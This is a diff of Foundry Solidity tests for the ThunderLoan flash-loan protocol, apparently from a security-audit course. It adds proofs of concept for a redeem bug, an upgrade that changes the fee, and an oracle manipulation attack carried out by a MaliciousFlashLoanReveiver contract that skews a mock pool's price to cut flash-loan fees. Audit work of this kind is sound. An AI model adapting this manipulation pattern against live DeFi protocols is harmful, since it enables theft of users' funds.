@@ -1,10 +1,19 @@
 // SPDX-License-Identifier: MIT
 pragma solidity 0.8.20;
 
-import { Test, console } from "forge-std/Test.sol";
+import { Test, console2 } from "forge-std/Test.sol";
 import { BaseTest, ThunderLoan } from "./BaseTest.t.sol";
 import { AssetToken } from "../../src/protocol/AssetToken.sol";
 import { MockFlashLoanReceiver } from "../mocks/MockFlashLoanReceiver.sol";
+import { ERC20Mock } from "../mocks/ERC20Mock.sol";
+import { MockTSwapPool } from "../mocks/MockTSwapPool.sol";
+import { MockPoolFactory } from "../mocks/MockPoolFactory.sol";
+import { ERC1967Proxy } from "@openzeppelin/contracts/proxy/ERC1967/ERC1967Proxy.sol";
+import { BuffMockPoolFactory } from "../mocks/BuffMockPoolFactory.sol";
+import { BuffMockTSwap } from "../mocks/BuffMockTSwap.sol";
+import { IERC20 } from "@openzeppelin/contracts/token/ERC20/IERC20.sol";
+import { IFlashLoanReceiver } from "../../src/interfaces/IFlashLoanReceiver.sol";
+import { ThunderLoanUpgraded } from "../../src/upgradedProtocol/ThunderLoanUpgraded.sol";
 
 contract ThunderLoanTest is BaseTest {
     uint256 constant AMOUNT = 10e18;
@@ -86,5 +95,139 @@ contract ThunderLoanTest is BaseTest {
 
         assertEq(mockFlashLoanReceiver.getBalanceDuring(), amountToBorrow + AMOUNT);
         assertEq(mockFlashLoanReceiver.getBalanceAfter(), AMOUNT - calculatedFee);
+    }
+
+    function testRedeemAfterLoan() public setAllowedToken hasDeposits {
+        uint256 amountToBorrow = AMOUNT * 10;
+        uint256 calculatedFee = thunderLoan.getCalculatedFee(tokenA, amountToBorrow);
+
+        vm.startPrank(user);
+        tokenA.mint(address(mockFlashLoanReceiver), calculatedFee); // fee
+        thunderLoan.flashloan(address(mockFlashLoanReceiver), tokenA, amountToBorrow, "");
+        vm.stopPrank();
+
+        uint256 amountToRedeem = type(uint256).max;
+        vm.startPrank(liquidityProvider);
+        thunderLoan.redeem(tokenA, amountToRedeem);
+    }
+
+    function testOracleManipulation() public {
+        // 1. setup contracts
+        thunderLoan = new ThunderLoan();
+        tokenA = new ERC20Mock();
+        proxy = new ERC1967Proxy(address(thunderLoan), "");
+        BuffMockPoolFactory pf = new BuffMockPoolFactory(address(weth));
+        address tswapPool = pf.createPool(address(tokenA));
+        
+
+        thunderLoan = ThunderLoan(address(proxy));
+        thunderLoan.initialize(address(pf));
+
+        // 2. fund Tswap
+        vm.startPrank(liquidityProvider);
+        tokenA.mint(liquidityProvider, 100e18);
+        weth.mint(liquidityProvider, 100e18);
+        tokenA.approve(tswapPool, 100e18);
+        weth.approve(tswapPool, 100e18);
+        BuffMockTSwap(tswapPool).deposit(100e18, 100e18, 100e18, block.timestamp);
+        vm.stopPrank(); 
+        // price: 1:1 
+        // 3. Fund ThunderLoan
+        vm.prank(thunderLoan.owner());
+        thunderLoan.setAllowedToken(tokenA, true);
+        // Fund
+        vm.startPrank(liquidityProvider);
+        tokenA.mint(liquidityProvider, 1000e18);
+        tokenA.approve(address(thunderLoan), 1000e18);
+        thunderLoan.deposit(tokenA, 1000e18);
+        vm.stopPrank();
+
+        // 1000 TokenA in ThunderLoan
+
+        // 4. manipulate the oracle price 
+        uint256 normalFee = thunderLoan.getCalculatedFee(tokenA, 100e18);
+        console2.log("normalFee", normalFee);
+
+        uint256 amountToBorrow = 50e18;
+        MaliciousFlashLoanReveiver flr = new MaliciousFlashLoanReveiver(
+            address(tswapPool), 
+            address(thunderLoan), 
+            address(thunderLoan.getAssetFromToken(IERC20(tokenA)))
+        );
+
+        vm.startPrank(user);
+        tokenA.mint(user, 300e18);
+        tokenA.mint(address(flr), 300e18);
+        thunderLoan.flashloan(address(flr), IERC20(tokenA), amountToBorrow, "");
+        vm.stopPrank();
+
+        uint256 attackFee = flr.feeone() + flr.feeTwo();
+        console2.log("attackFee", attackFee);
+        assert(attackFee < normalFee);
+    }
+
+    function testUpgradeBreaks() public {
+        uint256 feeBeforeUpgrade = thunderLoan.getFee();
+        vm.startPrank(thunderLoan.owner());
+        ThunderLoanUpgraded thunderLoanUpgraded = new ThunderLoanUpgraded();
+        thunderLoan.upgradeToAndCall(address(thunderLoanUpgraded), "");
+        uint256 feeAfterUpgrade = thunderLoan.getFee();
+        vm.stopPrank();
+        console2.log("feeBeforeUpgrade", feeBeforeUpgrade);
+        console2.log("feeAfterUpgrade", feeAfterUpgrade);
+        assert(feeBeforeUpgrade != feeAfterUpgrade);
+    }
+}
+
+contract MaliciousFlashLoanReveiver is IFlashLoanReceiver {
+    ThunderLoan thunderLoan;
+    address repayAddress;
+    BuffMockTSwap tswapPool;
+    bool attacked;
+    uint256 public feeone;
+    uint256 public feeTwo;
+    // 1. Swap TokenA borrowed for WETH
+    // 2. Take out ANOTHER flash loan, to show the difference
+
+    constructor(address _tswapPool, address _thunderLoan, address _repayAddress) {
+        tswapPool = BuffMockTSwap(_tswapPool);
+        thunderLoan = ThunderLoan(_thunderLoan);
+        repayAddress = _repayAddress;
+        attacked = false;
+    }
+
+    function executeOperation(
+        address token,
+        uint256 amount,
+        uint256 fee,
+        address initiator,
+        bytes calldata params
+    ) external returns (bool) {
+        if (!attacked) {
+            feeone = fee;
+            attacked = true;
+            uint256 wethAmount = tswapPool.getOutputAmountBasedOnInput(
+                amount,
+                100e18,
+                100e18
+            );
+            IERC20(token).approve(address(tswapPool), 50e18);
+            tswapPool.swapPoolTokenForWethBasedOnInputPoolToken(
+                50e18,
+                wethAmount,
+                block.timestamp
+            );
+
+            thunderLoan.flashloan(address(this), IERC20(token), amount, "");
+            // You can't repay when the another flashloan is in progress
+
+            IERC20(token).transfer(repayAddress, amount + fee);
+
+            return false;
+        } else {
+            feeTwo = fee;
+
+            IERC20(token).transfer(repayAddress, amount + fee);
+        }
     }
 }
